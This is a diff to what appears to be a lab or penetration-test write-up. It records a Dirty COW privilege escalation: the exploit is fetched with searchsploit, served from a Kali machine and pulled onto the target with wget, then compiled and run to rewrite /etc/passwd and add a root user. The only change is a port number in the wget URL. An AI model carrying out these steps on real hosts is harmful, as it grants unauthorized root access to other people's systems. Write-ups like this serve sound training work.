@@ -57,7 +57,7 @@ PubkeyAcceptedAlgorithms +ssh-rsa
 - I used the command, ```searchsploit -m 40839``` to download the exploit code
 ### Performing the Exploit
 - I invoked a webserver on my kali VM on port 8017 using ```python3 -m http.serer 8017``` 
-- I used ssh to access the target host using the samwise user. I then used the command, ```wget http://10.0.99.53/40839.c``` to retrieve the exploit from my Kali VM.
+- I used ssh to access the target host using the samwise user. I then used the command, ```wget http://10.0.99.53:8017/40839.c``` to retrieve the exploit from my Kali VM.
 - On the target host, I used the command, ```gcc 40839.c -o dirtycow -lpthread -lcrypt``` to create a program that runs the exploit.
 - I executed the program by typing ```./dirtycow```. I then entered a password as requested and let the program run. The program replaces the /etc/passwd file to add a root user with the provided password.
 - After the program succeeded, a new user had been created called "firefart" which was given the password I provided. The "firefart" user also has root access/permissions.
